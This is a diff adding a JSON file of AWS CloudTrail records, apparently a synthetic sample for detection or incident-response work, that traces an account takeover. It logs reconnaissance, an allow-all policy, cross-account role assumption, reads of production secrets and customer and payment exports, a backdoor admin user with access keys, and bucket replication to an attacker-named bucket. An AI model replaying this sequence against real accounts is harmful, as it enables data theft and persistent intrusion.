@@ -1,0 +1,425 @@
+{
+  "Records": [
+    {
+      "eventVersion": "1.08",
+      "userIdentity": {
+        "type": "IAMUser",
+        "principalId": "AIDAEXAMPLECOMPROMISED",
+        "arn": "arn:aws:iam::123456789012:user/dev-contractor",
+        "accountId": "123456789012",
+        "userName": "dev-contractor"
+      },
+      "eventTime": "2024-03-15T02:14:32Z",
+      "eventSource": "signin.amazonaws.com",
+      "eventName": "ConsoleLogin",
+      "awsRegion": "us-east-1",
+      "sourceIPAddress": "185.220.101.45",
+      "userAgent": "Mozilla/5.0 (X11; Linux x86_64) AppleWebKit/537.36",
+      "requestParameters": null,
+      "responseElements": { "ConsoleLogin": "Success" },
+      "errorCode": null,
+      "errorMessage": null,
+      "additionalEventData": {
+        "LoginTo": "https://console.aws.amazon.com/console/home",
+        "MobileVersion": "No",
+        "MFAUsed": "No"
+      }
+    },
+    {
+      "eventVersion": "1.08",
+      "userIdentity": {
+        "type": "IAMUser",
+        "principalId": "AIDAEXAMPLECOMPROMISED",
+        "arn": "arn:aws:iam::123456789012:user/dev-contractor",
+        "accountId": "123456789012",
+        "userName": "dev-contractor"
+      },
+      "eventTime": "2024-03-15T02:15:10Z",
+      "eventSource": "sts.amazonaws.com",
+      "eventName": "GetCallerIdentity",
+      "awsRegion": "us-east-1",
+      "sourceIPAddress": "185.220.101.45",
+      "userAgent": "aws-cli/2.15.0 Python/3.11.6",
+      "requestParameters": null,
+      "responseElements": {
+        "userId": "AIDAEXAMPLECOMPROMISED",
+        "account": "123456789012",
+        "arn": "arn:aws:iam::123456789012:user/dev-contractor"
+      },
+      "errorCode": null,
+      "errorMessage": null
+    },
+    {
+      "eventVersion": "1.08",
+      "userIdentity": {
+        "type": "IAMUser",
+        "principalId": "AIDAEXAMPLECOMPROMISED",
+        "arn": "arn:aws:iam::123456789012:user/dev-contractor",
+        "accountId": "123456789012",
+        "userName": "dev-contractor"
+      },
+      "eventTime": "2024-03-15T02:15:48Z",
+      "eventSource": "iam.amazonaws.com",
+      "eventName": "ListUsers",
+      "awsRegion": "us-east-1",
+      "sourceIPAddress": "185.220.101.45",
+      "userAgent": "aws-cli/2.15.0 Python/3.11.6",
+      "requestParameters": { "maxItems": 100 },
+      "responseElements": null,
+      "errorCode": null,
+      "errorMessage": null
+    },
+    {
+      "eventVersion": "1.08",
+      "userIdentity": {
+        "type": "IAMUser",
+        "principalId": "AIDAEXAMPLECOMPROMISED",
+        "arn": "arn:aws:iam::123456789012:user/dev-contractor",
+        "accountId": "123456789012",
+        "userName": "dev-contractor"
+      },
+      "eventTime": "2024-03-15T02:16:05Z",
+      "eventSource": "iam.amazonaws.com",
+      "eventName": "ListRoles",
+      "awsRegion": "us-east-1",
+      "sourceIPAddress": "185.220.101.45",
+      "userAgent": "aws-cli/2.15.0 Python/3.11.6",
+      "requestParameters": { "maxItems": 100 },
+      "responseElements": null,
+      "errorCode": null,
+      "errorMessage": null
+    },
+    {
+      "eventVersion": "1.08",
+      "userIdentity": {
+        "type": "IAMUser",
+        "principalId": "AIDAEXAMPLECOMPROMISED",
+        "arn": "arn:aws:iam::123456789012:user/dev-contractor",
+        "accountId": "123456789012",
+        "userName": "dev-contractor"
+      },
+      "eventTime": "2024-03-15T02:16:22Z",
+      "eventSource": "iam.amazonaws.com",
+      "eventName": "ListPolicies",
+      "awsRegion": "us-east-1",
+      "sourceIPAddress": "185.220.101.45",
+      "userAgent": "aws-cli/2.15.0 Python/3.11.6",
+      "requestParameters": { "scope": "Local", "maxItems": 100 },
+      "responseElements": null,
+      "errorCode": null,
+      "errorMessage": null
+    },
+    {
+      "eventVersion": "1.08",
+      "userIdentity": {
+        "type": "IAMUser",
+        "principalId": "AIDAEXAMPLECOMPROMISED",
+        "arn": "arn:aws:iam::123456789012:user/dev-contractor",
+        "accountId": "123456789012",
+        "userName": "dev-contractor"
+      },
+      "eventTime": "2024-03-15T02:17:01Z",
+      "eventSource": "s3.amazonaws.com",
+      "eventName": "ListBuckets",
+      "awsRegion": "us-east-1",
+      "sourceIPAddress": "185.220.101.45",
+      "userAgent": "aws-cli/2.15.0 Python/3.11.6",
+      "requestParameters": null,
+      "responseElements": null,
+      "errorCode": null,
+      "errorMessage": null
+    },
+    {
+      "eventVersion": "1.08",
+      "userIdentity": {
+        "type": "IAMUser",
+        "principalId": "AIDAEXAMPLECOMPROMISED",
+        "arn": "arn:aws:iam::123456789012:user/dev-contractor",
+        "accountId": "123456789012",
+        "userName": "dev-contractor"
+      },
+      "eventTime": "2024-03-15T02:17:45Z",
+      "eventSource": "ec2.amazonaws.com",
+      "eventName": "DescribeInstances",
+      "awsRegion": "us-east-1",
+      "sourceIPAddress": "185.220.101.45",
+      "userAgent": "aws-cli/2.15.0 Python/3.11.6",
+      "requestParameters": { "maxResults": 1000 },
+      "responseElements": null,
+      "errorCode": null,
+      "errorMessage": null
+    },
+    {
+      "eventVersion": "1.08",
+      "userIdentity": {
+        "type": "IAMUser",
+        "principalId": "AIDAEXAMPLECOMPROMISED",
+        "arn": "arn:aws:iam::123456789012:user/dev-contractor",
+        "accountId": "123456789012",
+        "userName": "dev-contractor"
+      },
+      "eventTime": "2024-03-15T02:18:30Z",
+      "eventSource": "iam.amazonaws.com",
+      "eventName": "CreatePolicy",
+      "awsRegion": "us-east-1",
+      "sourceIPAddress": "185.220.101.45",
+      "userAgent": "aws-cli/2.15.0 Python/3.11.6",
+      "requestParameters": {
+        "policyName": "TempAdminAccess",
+        "policyDocument": "{\"Version\":\"2012-10-17\",\"Statement\":[{\"Effect\":\"Allow\",\"Action\":\"*\",\"Resource\":\"*\"}]}"
+      },
+      "responseElements": {
+        "policy": {
+          "policyName": "TempAdminAccess",
+          "policyId": "ANPAEXAMPLEPOLICYID",
+          "arn": "arn:aws:iam::123456789012:policy/TempAdminAccess"
+        }
+      },
+      "errorCode": null,
+      "errorMessage": null
+    },
+    {
+      "eventVersion": "1.08",
+      "userIdentity": {
+        "type": "IAMUser",
+        "principalId": "AIDAEXAMPLECOMPROMISED",
+        "arn": "arn:aws:iam::123456789012:user/dev-contractor",
+        "accountId": "123456789012",
+        "userName": "dev-contractor"
+      },
+      "eventTime": "2024-03-15T02:18:55Z",
+      "eventSource": "iam.amazonaws.com",
+      "eventName": "AttachUserPolicy",
+      "awsRegion": "us-east-1",
+      "sourceIPAddress": "185.220.101.45",
+      "userAgent": "aws-cli/2.15.0 Python/3.11.6",
+      "requestParameters": {
+        "userName": "dev-contractor",
+        "policyArn": "arn:aws:iam::123456789012:policy/TempAdminAccess"
+      },
+      "responseElements": null,
+      "errorCode": null,
+      "errorMessage": null
+    },
+    {
+      "eventVersion": "1.08",
+      "userIdentity": {
+        "type": "IAMUser",
+        "principalId": "AIDAEXAMPLECOMPROMISED",
+        "arn": "arn:aws:iam::123456789012:user/dev-contractor",
+        "accountId": "123456789012",
+        "userName": "dev-contractor"
+      },
+      "eventTime": "2024-03-15T02:19:40Z",
+      "eventSource": "sts.amazonaws.com",
+      "eventName": "AssumeRole",
+      "awsRegion": "us-east-1",
+      "sourceIPAddress": "185.220.101.45",
+      "userAgent": "aws-cli/2.15.0 Python/3.11.6",
+      "requestParameters": {
+        "roleArn": "arn:aws:iam::987654321098:role/CrossAccountDataRole",
+        "roleSessionName": "temp-session",
+        "durationSeconds": 3600
+      },
+      "responseElements": {
+        "credentials": {
+          "accessKeyId": "ASIAEXAMPLEKEY123",
+          "expiration": "2024-03-15T03:19:40Z"
+        },
+        "assumedRoleUser": {
+          "assumedRoleId": "AROAEXAMPLEROLE:temp-session",
+          "arn": "arn:aws:sts::987654321098:assumed-role/CrossAccountDataRole/temp-session"
+        }
+      },
+      "errorCode": null,
+      "errorMessage": null
+    },
+    {
+      "eventVersion": "1.08",
+      "userIdentity": {
+        "type": "AssumedRole",
+        "principalId": "AROAEXAMPLEROLE:temp-session",
+        "arn": "arn:aws:sts::987654321098:assumed-role/CrossAccountDataRole/temp-session",
+        "accountId": "987654321098",
+        "sessionContext": {
+          "sessionIssuer": {
+            "type": "Role",
+            "principalId": "AROAEXAMPLEROLE",
+            "arn": "arn:aws:iam::987654321098:role/CrossAccountDataRole",
+            "accountId": "987654321098",
+            "userName": "CrossAccountDataRole"
+          }
+        }
+      },
+      "eventTime": "2024-03-15T02:20:15Z",
+      "eventSource": "secretsmanager.amazonaws.com",
+      "eventName": "GetSecretValue",
+      "awsRegion": "us-west-2",
+      "sourceIPAddress": "185.220.101.45",
+      "userAgent": "aws-cli/2.15.0 Python/3.11.6",
+      "requestParameters": {
+        "secretId": "prod/database/master-credentials"
+      },
+      "responseElements": null,
+      "errorCode": null,
+      "errorMessage": null
+    },
+    {
+      "eventVersion": "1.08",
+      "userIdentity": {
+        "type": "AssumedRole",
+        "principalId": "AROAEXAMPLEROLE:temp-session",
+        "arn": "arn:aws:sts::987654321098:assumed-role/CrossAccountDataRole/temp-session",
+        "accountId": "987654321098"
+      },
+      "eventTime": "2024-03-15T02:21:03Z",
+      "eventSource": "s3.amazonaws.com",
+      "eventName": "GetObject",
+      "awsRegion": "us-west-2",
+      "sourceIPAddress": "185.220.101.45",
+      "userAgent": "aws-cli/2.15.0 Python/3.11.6",
+      "requestParameters": {
+        "bucketName": "prod-customer-data-bucket",
+        "key": "exports/customers-full-2024-03.csv"
+      },
+      "responseElements": null,
+      "errorCode": null,
+      "errorMessage": null
+    },
+    {
+      "eventVersion": "1.08",
+      "userIdentity": {
+        "type": "AssumedRole",
+        "principalId": "AROAEXAMPLEROLE:temp-session",
+        "arn": "arn:aws:sts::987654321098:assumed-role/CrossAccountDataRole/temp-session",
+        "accountId": "987654321098"
+      },
+      "eventTime": "2024-03-15T02:21:44Z",
+      "eventSource": "s3.amazonaws.com",
+      "eventName": "GetObject",
+      "awsRegion": "us-west-2",
+      "sourceIPAddress": "185.220.101.45",
+      "userAgent": "aws-cli/2.15.0 Python/3.11.6",
+      "requestParameters": {
+        "bucketName": "prod-customer-data-bucket",
+        "key": "exports/payments-2024-Q1.csv"
+      },
+      "responseElements": null,
+      "errorCode": null,
+      "errorMessage": null
+    },
+    {
+      "eventVersion": "1.08",
+      "userIdentity": {
+        "type": "IAMUser",
+        "principalId": "AIDAEXAMPLECOMPROMISED",
+        "arn": "arn:aws:iam::123456789012:user/dev-contractor",
+        "accountId": "123456789012",
+        "userName": "dev-contractor"
+      },
+      "eventTime": "2024-03-15T02:22:10Z",
+      "eventSource": "iam.amazonaws.com",
+      "eventName": "CreateUser",
+      "awsRegion": "us-east-1",
+      "sourceIPAddress": "185.220.101.45",
+      "userAgent": "aws-cli/2.15.0 Python/3.11.6",
+      "requestParameters": {
+        "userName": "backup-svc-account"
+      },
+      "responseElements": {
+        "user": {
+          "userName": "backup-svc-account",
+          "userId": "AIDAEXAMPLENEWUSER",
+          "arn": "arn:aws:iam::123456789012:user/backup-svc-account",
+          "createDate": "2024-03-15T02:22:10Z"
+        }
+      },
+      "errorCode": null,
+      "errorMessage": null
+    },
+    {
+      "eventVersion": "1.08",
+      "userIdentity": {
+        "type": "IAMUser",
+        "principalId": "AIDAEXAMPLECOMPROMISED",
+        "arn": "arn:aws:iam::123456789012:user/dev-contractor",
+        "accountId": "123456789012",
+        "userName": "dev-contractor"
+      },
+      "eventTime": "2024-03-15T02:22:35Z",
+      "eventSource": "iam.amazonaws.com",
+      "eventName": "CreateAccessKey",
+      "awsRegion": "us-east-1",
+      "sourceIPAddress": "185.220.101.45",
+      "userAgent": "aws-cli/2.15.0 Python/3.11.6",
+      "requestParameters": {
+        "userName": "backup-svc-account"
+      },
+      "responseElements": {
+        "accessKey": {
+          "userName": "backup-svc-account",
+          "accessKeyId": "AKIAEXAMPLEBACKDOOR1",
+          "status": "Active",
+          "createDate": "2024-03-15T02:22:35Z"
+        }
+      },
+      "errorCode": null,
+      "errorMessage": null
+    },
+    {
+      "eventVersion": "1.08",
+      "userIdentity": {
+        "type": "IAMUser",
+        "principalId": "AIDAEXAMPLECOMPROMISED",
+        "arn": "arn:aws:iam::123456789012:user/dev-contractor",
+        "accountId": "123456789012",
+        "userName": "dev-contractor"
+      },
+      "eventTime": "2024-03-15T02:23:00Z",
+      "eventSource": "iam.amazonaws.com",
+      "eventName": "AttachUserPolicy",
+      "awsRegion": "us-east-1",
+      "sourceIPAddress": "185.220.101.45",
+      "userAgent": "aws-cli/2.15.0 Python/3.11.6",
+      "requestParameters": {
+        "userName": "backup-svc-account",
+        "policyArn": "arn:aws:iam::aws:policy/AdministratorAccess"
+      },
+      "responseElements": null,
+      "errorCode": null,
+      "errorMessage": null
+    },
+    {
+      "eventVersion": "1.08",
+      "userIdentity": {
+        "type": "IAMUser",
+        "principalId": "AIDAEXAMPLECOMPROMISED",
+        "arn": "arn:aws:iam::123456789012:user/dev-contractor",
+        "accountId": "123456789012",
+        "userName": "dev-contractor"
+      },
+      "eventTime": "2024-03-15T02:23:55Z",
+      "eventSource": "s3.amazonaws.com",
+      "eventName": "PutBucketReplication",
+      "awsRegion": "us-east-1",
+      "sourceIPAddress": "185.220.101.45",
+      "userAgent": "aws-cli/2.15.0 Python/3.11.6",
+      "requestParameters": {
+        "bucketName": "prod-customer-data-bucket",
+        "ReplicationConfiguration": {
+          "Role": "arn:aws:iam::123456789012:role/ReplicationRole",
+          "Rules": [{
+            "Status": "Enabled",
+            "Destination": {
+              "Bucket": "arn:aws:s3:::attacker-exfil-bucket-xk9m",
+              "Account": "999999999999"
+            }
+          }]
+        }
+      },
+      "responseElements": null,
+      "errorCode": null,
+      "errorMessage": null
+    }
+  ]
+}
